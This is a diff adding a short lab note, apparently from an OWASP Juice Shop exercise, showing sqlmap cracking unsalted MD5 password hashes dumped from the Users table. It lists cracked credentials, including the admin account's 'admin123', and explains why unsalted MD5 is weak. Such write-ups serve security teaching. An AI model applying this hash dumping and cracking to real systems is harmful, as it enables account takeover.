@@ -1,0 +1,17 @@
+# A04 Cryptographic Failures  --  crack unsalted MD5 password hashes  (tool: sqlmap built-in cracker)
+
+sqlmap recognised the Users.password column as unsalted MD5 and recovered the plaintexts
+by dictionary attack (cracked values shown in parentheses beside each hash):
+
++----------------------------+---------------------------------------------+
+| admin@juice-sh.op          | 0192023a7bbd73250516f069df18b500 (admin123) |
+| demo                       | fe01ce2a7fbac8fafaed7c982a04e229 (demo)     |
+| ethereum@juice-sh.op       | 2c17c6393771ee3048ae34d6b380c5ec (private)  |
++----------------------------+---------------------------------------------+
+
+  -> admin@juice-sh.op : 0192023a7bbd73250516f069df18b500  =  admin123
+
+  Why it's a crypto failure:
+    * MD5 is a fast, broken hash  ->  billions of guesses/sec
+    * the hashes are UNSALTED     ->  identical passwords share a hash,
+                                      rainbow-table / dictionary lookup is instant
